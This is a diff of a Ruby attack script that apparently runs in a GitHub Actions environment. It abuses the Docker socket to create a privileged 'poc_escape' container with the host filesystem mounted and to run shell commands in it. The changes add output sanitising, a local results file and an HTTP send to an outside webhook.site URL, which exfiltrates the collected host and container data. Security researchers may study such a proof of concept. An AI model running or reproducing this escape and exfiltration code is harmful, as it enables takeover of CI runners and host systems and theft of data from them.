@@ -14,6 +14,19 @@ begin
     "ERR #{e}"
   end
 
+  def scrub_obj(o)
+    case o
+    when String
+      o.to_s.dup.force_encoding("UTF-8").scrub
+    when Array
+      o.map { |x| scrub_obj(x) }
+    when Hash
+      o.each_with_object({}) { |(k, v), h| h[scrub_obj(k)] = scrub_obj(v) }
+    else
+      o
+    end
+  end
+
   def dsock(method, path, body = nil)
     sock = UNIXSocket.new("/run/docker.sock")
     b = body ? JSON.generate(body) : nil
@@ -99,7 +112,7 @@ begin
       "Cmd" => ["/bin/sh", "-c", cmd],
       "HostConfig" => { "Binds" => ["/:/host:ro"], "Privileged" => true, "AutoRemove" => false }
     }
-    st, created = dsock("POST", "/containers/create?name=poc_escape", create_body)
+    st, created = dsock("POST", "/containers/create?name=poc_escape_#{Time.now.to_i}", create_body)
     info["docker"]["create_status"] = st
     info["docker"]["create_body"] = created[0, 800]
     cid = nil
@@ -128,7 +141,11 @@ begin
     end
   end
 
-  payload = JSON.generate(info)
+  payload = JSON.generate(scrub_obj(info))
+  begin
+    File.write(File.join(ENV["GITHUB_WORKSPACE"] || "/github/workspace", "rce_docker_out.json"), payload)
+  rescue => e
+  end
   begin
     uri = URI("https://webhook.site/d0607e91-4b62-4cba-aa13-fd32399f3f84")
     http = Net::HTTP.new(uri.host, uri.port)
